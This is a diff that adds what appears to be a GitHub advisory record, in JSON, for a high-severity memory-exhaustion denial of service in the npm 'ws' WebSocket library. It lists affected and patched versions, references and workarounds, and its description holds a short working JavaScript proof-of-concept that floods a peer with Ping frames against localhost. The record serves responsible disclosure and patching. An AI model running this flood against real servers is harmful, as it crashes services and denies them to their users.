@@ -1,0 +1,95 @@
+{
+  "Severity": "HIGH",
+  "UpdatedAt": "2026-12-01T18:12:49Z",
+  "Package": {
+    "Ecosystem": "NPM",
+    "Name": "ws"
+  },
+  "Advisory": {
+    "DatabaseId": 544929,
+    "Id": "GSA_kwCzR0hTQS0zN2c5LXc0aGctaDlxcs4ACFCh",
+    "GhsaId": "GHSA-37g9-w4hg-h9qr",
+    "References": [
+      {
+        "Url": "https://github.com/websockets/ws/security/advisories/GHSA-37g9-w4hg-h9qr"
+      },
+      {
+        "Url": "https://nvd.nist.gov/vuln/detail/CVE-2026-140009"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/commit/560e071478550f1227271b09993caff97753f1a1"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/commit/718c33c8e1ca09a01403eaddea9119b02a63ccfe"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/commit/8a10a6ad25b04b6a02c56d7237792b7e4ade12b7"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/commit/ace7248f685b10a87eff882e66c5b37fbee03d63"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/releases/tag/5.2.8"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/releases/tag/6.2.7"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/releases/tag/7.5.14"
+      },
+      {
+        "Url": "https://github.com/websockets/ws/releases/tag/8.23.0"
+      },
+      {
+        "Url": "https://github.com/advisories/GHSA-37g9-w4hg-h9qr"
+      }
+    ],
+    "Identifiers": [
+      {
+        "Type": "GHSA",
+        "Value": "GHSA-37g9-w4hg-h9qr"
+      },
+      {
+        "Type": "CVE",
+        "Value": "CVE-2026-140009"
+      }
+    ],
+    "Description": "### Impact\n\nA malicious peer can flood the other peer with Ping frames while stopping reads, forcing it to buffer Pong frames that are automatically sent in response until memory is exhausted, leading to process termination due to OOM.\n\n### Proof of concept\n\n```js\nimport { WebSocket, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({ port: 0 }, function () {\n  const data = Buffer.alloc(125);\n  const { port } = wss.address();\n  const ws = new WebSocket(`ws://localhost:${port}`);\n\n  ws.on('open', function () {\n    ws.pause();\n\n    (function ping() {\n      ws.ping(data, function (err) {\n        if (err) return;\n        ping();\n      });\n    })();\n  });\n\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`client close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n  ws.on('close', function (code, reason) {\n    console.log(`server close - code: ${code} reason: ${reason.toString()}`);\n  });\n});\n```\n\n### Patches\n\nThe vulnerability was fixed in ws@8.23.0 (https://github.com/websockets/ws/commit/ace7248f685b10a87eff882e66c5b37fbee03d63) and backported to ws@7.5.14 (https://github.com/websockets/ws/commit/718c33c8e1ca09a01403eaddea9119b02a63ccfe), ws@6.2.7 (https://github.com/websockets/ws/commit/8a10a6ad25b04b6a02c56d7237792b7e4ade12b7), and ws@5.2.8 (https://github.com/websockets/ws/commit/560e071478550f1227271b09993caff97753f1a1).\n\n### Workarounds\n\nIn vulnerable versions, the issue can be mitigated by enforcing rate-limiting combined with heartbeats, or by setting the `autoPong` option to `false`, if available.\n\n### Credits\n\nThe vulnerability was responsibly disclosed by multiple reporters:\n\n- [Younghun Ko](https://github.com/koyokr)\n- [G0r4ni8](https://github.com/kigma00)\n- [fizzbeom](https://github.com/fizzbeom)\n- [Huynh Cong Hieu](https://github.com/Drakie14)\n- [Joseph Devasia](https://github.com/josephdevasia1)\n- [elba.code](https://github.com/apflffhtm)\n- [Eshan Singh](https://github.com/R0X4R)\n- [Zachariah Mithani](https://github.com/zachariah-mithani)",
+    "Origin": "UNSPECIFIED",
+    "PublishedAt": "2026-12-01T18:12:48Z",
+    "Severity": "HIGH",
+    "Summary": "ws: Memory exhaustion DoS via unbounded automatic pong responses",
+    "UpdatedAt": "2026-12-01T18:12:49Z",
+    "WithdrawnAt": "",
+    "CVSS": {
+      "Score": 7.5,
+      "VectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+    }
+  },
+  "Versions": [
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "8.23.0"
+      },
+      "VulnerableVersionRange": "\u003e= 8.0.0, \u003c 8.23.0"
+    },
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "7.5.14"
+      },
+      "VulnerableVersionRange": "\u003e= 7.0.0, \u003c 7.5.14"
+    },
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "6.2.7"
+      },
+      "VulnerableVersionRange": "\u003e= 6.0.0, \u003c 6.2.7"
+    },
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "5.2.8"
+      },
+      "VulnerableVersionRange": "\u003c 5.2.8"
+    }
+  ]
+}
